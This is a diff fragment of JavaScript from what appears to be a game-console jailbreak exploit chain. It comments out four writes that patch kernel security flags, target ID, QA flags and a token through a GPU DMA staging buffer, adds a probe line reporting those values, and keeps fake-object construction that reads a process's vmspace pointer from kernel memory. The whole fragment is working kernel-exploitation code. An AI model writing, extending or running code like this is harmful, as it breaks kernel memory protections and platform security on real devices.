@@ -3752,11 +3752,16 @@ if (p12AlreadyJb) {
   return;
 }
 
-// Patch the GPU source copy with MotoSquid-style flag values (no CPU write to the protected kernel page)
-stage_write64(stage_view, p12_src_off + p12SfPageOff, p12SfFlags | 0x14n);
-stage_write64(stage_view, p12_src_off + p12SfPageOff + 8, (p12SfTarget & ~0xff00n) | 0x8200n);
-stage_write64(stage_view, p12_src_off + p12SfPageOff + 0x24, 0x0000000000010300n);
-stage_write64(stage_view, p12_src_off + p12SfPageOff + 0x88, 0x0000000100000000n);
+probePost('option-c-rw-only', `secflags_untouched=1|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
+// OPTION C: do NOT modify the GPU source copy. The DMA below still runs but writes the
+// unchanged kernel page back to itself (no-op). This leaves system-wide security_flags,
+// target_id, qa_flags, utoken at retail values. PoxiiTV kstuff-14.23-fixed.elf applies the
+// equivalent ShellCore/sandbox/install/debug-settings patches as a late payload. Reverting
+// to vanilla ElNino = uncomment the four stage_write64 calls below.
+// stage_write64(stage_view, p12_src_off + p12SfPageOff, p12SfFlags | 0x14n);
+// stage_write64(stage_view, p12_src_off + p12SfPageOff + 8, (p12SfTarget & ~0xff00n) | 0x8200n);
+// stage_write64(stage_view, p12_src_off + p12SfPageOff + 0x24, 0x0000000000010300n);
+// stage_write64(stage_view, p12_src_off + p12SfPageOff + 0x88, 0x0000000100000000n);
 // payload 5: proc+0x200 -> vmspace pointer (8 bytes)
 p12fdBuildFake(0x11c00, 0x1000, p12fdProc + 0x200n, 8);
 p12_frame(4, p12fdPWfd, stage.backing + 0x11c00, 0x400);
